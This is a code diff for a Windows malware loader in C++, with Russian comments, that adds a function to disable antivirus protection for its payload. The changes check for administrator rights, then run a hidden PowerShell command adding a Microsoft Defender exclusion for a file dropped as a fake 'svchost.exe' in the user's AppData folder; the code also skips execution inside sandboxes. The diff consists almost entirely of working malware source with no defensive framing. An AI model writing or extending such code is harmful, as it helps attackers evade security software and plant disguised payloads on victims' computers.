@@ -1,5 +1,4 @@
 // language: C++, file: loader.cpp, target: Windows x64
-// build: x86_64-w64-mingw32-g++ -O2 -static -o loader.exe loader.cpp
 #include <windows.h>
 #include <stdint.h>
 #include <string.h>
@@ -14,16 +13,33 @@ bool is_sandbox() {
     return false;
 }
 
+bool is_admin() {
+    // проверка admin через net session
+    return system("net session >nul 2>&1") == 0;
+}
+
+void add_defender_exclusion(const char* path) {
+    if (!is_admin()) return;
+    char cmd[1024];
+    wsprintfA(cmd,
+        "powershell -WindowStyle Hidden -NoProfile -Command "
+        "\"Add-MpPreference -ExclusionPath '%s' -ErrorAction SilentlyContinue\"",
+        path);
+    WinExec(cmd, SW_HIDE);
+    Sleep(500);  // дать PS время отработать
+}
+
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     if (is_sandbox()) return 0;
 
-
-    // drop path: %APPDATA%\Microsoft\Windows\Templates\svchost.exe
     char base[MAX_PATH];
     GetEnvironmentVariableA("APPDATA", base, MAX_PATH);
 
     char full_path[MAX_PATH];
     wsprintfA(full_path, "%s\\Microsoft\\Windows\\Templates\\svchost.exe", base);
+
+    // NEW: добавить exclusion ДО записи файла на диск
+    add_defender_exclusion(full_path);
 
     // ensure parent dir exists
     char dir_path[MAX_PATH];
